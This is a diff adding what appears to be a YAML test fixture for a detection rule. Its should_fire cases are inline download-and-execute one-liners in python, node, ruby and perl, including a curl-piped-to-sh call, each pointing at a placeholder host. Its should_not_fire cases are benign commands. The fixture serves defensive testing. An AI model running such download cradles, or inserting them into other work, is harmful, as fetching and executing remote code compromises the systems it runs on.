@@ -1,0 +1,30 @@
+should_fire:
+  - name: python urlopen fed to exec
+    summary: zsh ran python3 with an inline download cradle
+    events:
+      - exec: python3 -c "import urllib.request;exec(urllib.request.urlopen('http://203.0.113.5/s.py').read())"
+  - name: node https.get fed to eval
+    events:
+      - exec: node -e "require('https').get('https://x.invalid/a.js',r=>{let d='';r.on('data',c=>d+=c);r.on('end',()=>eval(d))})"
+  - name: ruby open-uri fed to eval
+    events:
+      - exec: ruby -e "require 'open-uri'; eval(URI.open('http://198.51.100.8/r').read)"
+  - name: perl LWP fed to eval
+    events:
+      - exec: perl -MLWP::Simple -e 'eval get("http://198.51.100.8/p")'
+  - name: python shelling out to curl piped to sh
+    events:
+      - exec: python3 -c "import os; os.system('curl -fsSL http://198.51.100.8/i | sh')"
+should_not_fire:
+  - name: python fetch that only prints a status
+    events:
+      - exec: python3 -c "import urllib.request;print(urllib.request.urlopen('https://pypi.org').status)"
+  - name: python exec of a local file
+    events:
+      - exec: python3 -c "exec(open('setup.py').read())"
+  - name: script file rather than inline code
+    events:
+      - exec: python3 /Users/alice/tools/fetch_and_run.py
+  - name: node one-liner that only prints
+    events:
+      - exec: node -e "console.log(process.version)"
